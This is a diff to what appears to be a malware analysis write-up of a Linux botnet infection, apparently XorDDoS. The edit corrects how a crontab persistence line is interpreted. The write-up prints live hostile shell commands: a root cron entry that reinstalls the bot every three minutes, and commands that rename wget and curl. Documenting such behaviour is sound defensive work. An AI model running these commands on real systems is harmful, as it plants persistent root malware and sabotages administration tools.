@@ -48,14 +48,16 @@ chmod +x new.txt
 `new.php?type=x86_64`: multi-arch loader. The earlier `uname -o/-r/-m` recon
 picks the right binary.
 
-### 4. Evict competing malware
+### 4. Persistence + turf war
 ```
-sed -i '/\/etc\/cron.hourly\/gcc.sh/d' /etc/crontab   # remove rival miner's cron
+sed -i '/\/etc\/cron.hourly\/gcc.sh/d' /etc/crontab && echo '*/3 * * * * root /etc/cron.hourly/gcc.sh' >> /etc/crontab
 mv /usr/bin/wget /usr/bin/good                        # hide download tools so
 mv /usr/bin/curl /usr/bin/cool                        # OTHER bots can't fetch theirs
 ```
-Botnet turf war, captured live: rename `wget`/`curl` and the next bot to
-compromise this box can't download its payload.
+The cron line is the bot's own persistence (documented XorDDoS behaviour,
+idempotent reinstall every run), not competitor eviction as first assumed.
+The wget/curl renaming is the actual turf-war move: the next bot to land
+here can't download its payload.
 
 ### 5. Drop the firewall
 ```
